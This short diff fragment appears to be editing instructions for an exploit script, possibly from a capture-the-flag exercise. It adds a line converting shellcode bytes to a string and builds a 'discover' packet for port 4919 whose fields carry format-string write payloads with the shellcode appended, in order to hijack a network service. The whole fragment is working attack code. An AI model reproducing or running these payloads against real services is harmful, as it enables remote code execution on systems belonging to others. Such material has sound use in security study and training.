@@ -12,3 +12,9 @@ Replace lines 11-21 with:
 - `  d += bytes([0])`
 - `  d += struct.pack('>I', len(func)) + func.encode('latin1')`
 - `  d += bytes([0x2, 0xc3, 0x51])`
+
+Add a line at 37:
+- `shellcode_str = “”.join([chr(b) for b in shellcode])`
+
+And replace line 39 with:
+- `p = gen_discover_packet(4919, 1, '\x85\xfe%1$*1$x%18x%165$ln' + shellcode_str, '\x85\xfe%18472249x%93$ln', 'ad', 'main')`
